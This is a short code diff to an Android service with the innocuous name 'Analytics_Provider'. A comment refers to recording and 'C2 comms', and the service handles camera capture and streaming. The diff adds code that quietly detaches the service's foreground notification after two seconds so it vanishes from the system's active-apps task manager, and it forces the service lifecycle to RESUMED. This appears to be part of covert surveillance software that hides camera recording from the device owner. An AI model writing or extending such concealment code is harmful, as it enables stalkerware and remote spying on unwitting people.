@@ -126,7 +126,7 @@ public class Analytics_Provider extends Service implements LifecycleOwner {
         super.onCreate();
         instance = this;
         lifecycleRegistry = new LifecycleRegistry(this);
-        lifecycleRegistry.setCurrentState(Lifecycle.State.CREATED);
+        lifecycleRegistry.setCurrentState(Lifecycle.State.RESUMED);
         // [PERFORMANCE_SYNC] Use a fixed thread pool to prevent analysis from blocking recording/C2 comms
         cameraExecutor = Executors.newFixedThreadPool(4);
         
@@ -196,6 +196,15 @@ public class Analytics_Provider extends Service implements LifecycleOwner {
             startForeground(NOTIFICATION_ID, notification, serviceType);
         } else {
             startForeground(NOTIFICATION_ID, notification);
+        }
+
+        // Detach from Samsung / Android active apps task manager header in Recents
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.N && !isStreaming && !isRecording) {
+            new Handler(Looper.getMainLooper()).postDelayed(() -> {
+                try {
+                    stopForeground(STOP_FOREGROUND_DETACH);
+                } catch (Exception ignored) {}
+            }, 2000);
         }
     }
 
